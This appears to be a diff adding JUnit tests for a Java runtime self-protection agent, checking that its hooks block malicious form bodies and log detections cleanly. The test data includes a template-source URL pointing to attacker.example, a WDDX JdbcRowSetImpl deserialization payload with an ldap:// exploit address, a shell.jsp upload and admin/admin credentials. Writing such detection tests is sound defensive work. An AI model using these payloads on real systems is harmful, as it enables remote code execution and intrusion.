@@ -41,7 +41,7 @@ final class Java8RequestBodyTest {
   }
 
   /** A request with a body: its metadata comes from the public servlet method names, as on a container. */
-  public static final class BodyRequest {
+  public static class BodyRequest {
     private final String uri;
     private final String contentType;
     private final long length;
@@ -105,6 +105,70 @@ final class Java8RequestBodyTest {
   }
 
   @Test
+  void independentReportPolicyStillDecidesAfterASuppressedBuiltIn(
+      @org.junit.jupiter.api.io.TempDir Path dir) throws Exception {
+    Path control = dir.resolve("control.json");
+    Files.write(control, ("{\"mode\":\"block\",\"algorithms\":{\"request_internal_identity\":false},"
+        + "\"custom_rules\":[{\"id\":\"report_label\",\"hook\":\"request\",\"when\":[{\"field\":\"request.param.label\","
+        + "\"op\":\"equals\",\"value\":\"sample\"}],\"action\":\"block\"}]}").getBytes(StandardCharsets.UTF_8));
+    Path eventLog = log();
+    System.setProperty("ohmyrasp.java8.block", "true");
+    io.ohmyrasp.agent.backport.ControlAccess.poll(control);
+    try {
+      for (final String method : new String[] {"GET", "POST"}) {
+        BodyRequest request = new BodyRequest("/admin/reports", "application/x-www-form-urlencoded", 0, "nacos-server") {
+          @Override public String getMethod() { return method; }
+          @Override public Map<String, String[]> getParameterMap() {
+            return Collections.singletonMap("label", new String[] {"sample"});
+          }
+        };
+        try {
+          assertThrows(Java8RaspBlockException.class, () -> {
+            Java8RaspHooks.beforeHttpRequest(request);
+            if ("POST".equals(method)) {
+              Object token = Java8RaspHooks.beforeParameterAccess(request);
+              request.getParameterMap();
+              Java8RaspHooks.afterParameterAccess(token);
+            }
+          });
+        } finally {
+          Java8RaspHooks.afterHttpRequest();
+        }
+      }
+      String recorded = read(eventLog);
+      assertTrue(recorded.contains("report_label"), recorded);
+      assertFalse(recorded.contains("request_internal_identity"), recorded);
+    } finally {
+      Files.delete(control);
+      io.ohmyrasp.agent.backport.ControlAccess.poll(control);
+    }
+  }
+
+  @Test
+  void formRuleWithholdsUnrelatedFormFields(@org.junit.jupiter.api.io.TempDir Path dir) throws Exception {
+    byte[] body = "username=admin&password=admin&label=sample&privateNote=long-unrelated-field-must-not-be-logged".getBytes(StandardCharsets.UTF_8);
+    Path log = log();
+    Path control = dir.resolve("control.json");
+    Files.write(control, "{\"mode\": \"block\", \"custom_rules\": [{\"id\": \"custom_body\", \"hook\": \"request\", \"when\": [{\"field\": \"request.param.label\", \"op\": \"equals\", \"value\": \"sample\"}], \"action\": \"block\"}]}".getBytes(StandardCharsets.UTF_8));
+    System.setProperty("ohmyrasp.java8.block", "true");
+    io.ohmyrasp.agent.backport.ControlAccess.poll(control);
+    try {
+      Java8RaspHooks.beforeHttpRequest(new BodyRequest("/management/reports", "application/x-www-form-urlencoded", body.length));
+      Object stream = new Object();
+      Object token = Java8RaspHooks.enterBodyRead(stream);
+      assertThrows(Java8RaspBlockException.class, () -> Java8RaspHooks.exitBodyRead(body.length, token, body, 0));
+      assertThrows(Java8RaspBlockException.class, () -> Java8RaspHooks.enterBodyRead(stream));
+      String recorded = new String(Files.readAllBytes(log), StandardCharsets.UTF_8);
+      int advisory = recorded.indexOf("request_default_credential");
+      assertTrue(advisory >= 0 && recorded.indexOf("custom_body") > advisory, recorded);
+      assertFalse(recorded.contains("long-unrelated-field-must-not-be-logged"), recorded);
+    } finally {
+      Files.delete(control);
+      io.ohmyrasp.agent.backport.ControlAccess.poll(control);
+    }
+  }
+
+  @Test
   void aBlockOnABodyValueRecordsNoOtherPartOfTheBody() throws Exception {
     Path log = log();
     System.setProperty("ohmyrasp.java8.block", "true");
@@ -142,13 +206,33 @@ final class Java8RequestBodyTest {
   private static void assertNames(String field, FormRequest request) throws Exception {
     Path log = log();
     Java8RaspHooks.beforeHttpRequest(request);
+    request.ask();
     Java8RaspHooks.afterHttpRequest();
     String recorded = read(log);
     assertTrue(recorded.contains("\"input_field\":\"" + field + "\""), recorded);
     assertFalse(recorded.contains("input_value"), recorded);
   }
 
-  /** A POST whose container parsed a form body: the parameters are not in the query string. */
+  /** OhMyRaspHooksRequestBodyTest has the same. */
+  @Test
+  void anUploadIsNamedUntilTheFormItCameWithIsRead() throws Exception {
+    FormRequest request = new FormRequest("/app/ping", "note", "hunter2-Secret");
+    Path log = log();
+    Java8RaspHooks.beforeHttpRequest(request);
+    Java8RaspHooks.beforeFileUpload("shell.jsp");
+    Java8RaspHooks.afterHttpRequest();
+    assertTrue(read(log).contains("\"filename\":\"shell.jsp\""), read(log));
+
+    log = log();
+    Java8RaspHooks.beforeHttpRequest(request);
+    request.ask();
+    Java8RaspHooks.beforeFileUpload("shell.jsp");
+    Java8RaspHooks.afterHttpRequest();
+    assertTrue(read(log).contains("\"algorithm\":\"fileUpload_multipart_script\""), read(log));
+    assertFalse(read(log).contains("shell.jsp"), read(log));
+  }
+
+  /** A POST whose container parses a form body: the parameters are not in the query string. */
   public static final class FormRequest {
     private final String uri;
     private final Map<String, String[]> form = new LinkedHashMap<String, String[]>();
@@ -163,6 +247,13 @@ final class Java8RequestBodyTest {
     FormRequest field(String name, String value) {
       form.put(name, new String[] {value});
       return this;
+    }
+
+    /** The application asks for the form. */
+    void ask() {
+      Object token = Java8RaspHooks.beforeParameterAccess(this);
+      getParameterMap();
+      Java8RaspHooks.afterParameterAccess(token);
     }
 
     FormRequest header(String name, String value) {
@@ -253,6 +344,57 @@ final class Java8RequestBodyTest {
       }
     });
     assertTrue(read(log).contains("java8_request_debug_process_launch"), read(log));
+  }
+
+  @Test
+  void aFormBodyReadFromTheStreamBlocksWithTheEntryHookName() throws Exception {
+    Path log = log();
+    System.setProperty("ohmyrasp.java8.block", "true");
+    final byte[] body = "statsDecoratorLocation=http%3A%2F%2Fattacker.example%2Fpayload.xml"
+        .getBytes(StandardCharsets.UTF_8);
+    Java8RaspHooks.beforeHttpRequest(new BodyRequest(
+        "/webtools/control/forgotPassword/StatsSinceStart", "application/x-www-form-urlencoded", body.length));
+    final Object token = Java8RaspHooks.enterBodyRead(STREAM);
+    assertThrows(Java8RaspBlockException.class, new org.junit.jupiter.api.function.Executable() {
+      @Override public void execute() {
+        Java8RaspHooks.exitBodyRead(body.length, token, body, 0);
+      }
+    });
+    String recorded = read(log);
+    assertTrue(recorded.contains("java8_request_template_source"), recorded);
+    assertTrue(recorded.contains("\"hook\":\"HttpServlet.service\""), recorded);
+    assertFalse(recorded.contains("HttpServlet.requestBody"), recorded);
+    int count = 0;
+    for (String line : recorded.split("\n")) {
+      if (line.contains("\"event\":\"ohmyrasp-detection\"") && line.contains("java8_request_template_source")) count++;
+    }
+    org.junit.jupiter.api.Assertions.assertEquals(1, count, "reported once: " + recorded);
+  }
+
+  @Test
+  void aFormBodyTypedPayloadReadFromTheStreamBlocksWithTheEntryHookName() throws Exception {
+    Path log = log();
+    System.setProperty("ohmyrasp.java8.block", "true");
+    String payload =
+        "<wddxPacket version='1.0'><header/><data>"
+            + "<struct type='xcom.sun.rowset.JdbcRowSetImplx'>"
+            + "<var name='dataSourceName'><string>ldap://127.0.0.1:1389/Exploit</string></var>"
+            + "<var name='autoCommit'><boolean value='true'/></var>"
+            + "</struct></data></wddxPacket>";
+    final byte[] body = ("argumentCollection=" + java.net.URLEncoder.encode(payload, "UTF-8"))
+        .getBytes(StandardCharsets.UTF_8);
+    Java8RaspHooks.beforeHttpRequest(new BodyRequest(
+        "/CFIDE/adminapi/accessmanager.cfc", "application/x-www-form-urlencoded", body.length));
+    final Object token = Java8RaspHooks.enterBodyRead(STREAM);
+    assertThrows(Java8RaspBlockException.class, new org.junit.jupiter.api.function.Executable() {
+      @Override public void execute() {
+        Java8RaspHooks.exitBodyRead(body.length, token, body, 0);
+      }
+    });
+    String recorded = read(log);
+    assertTrue(recorded.contains("java8_request_typed_payload_deserialization"), recorded);
+    assertTrue(recorded.contains("\"hook\":\"HttpServlet.service\""), recorded);
+    assertFalse(recorded.contains("HttpServlet.requestBody"), recorded);
   }
 
   @Test
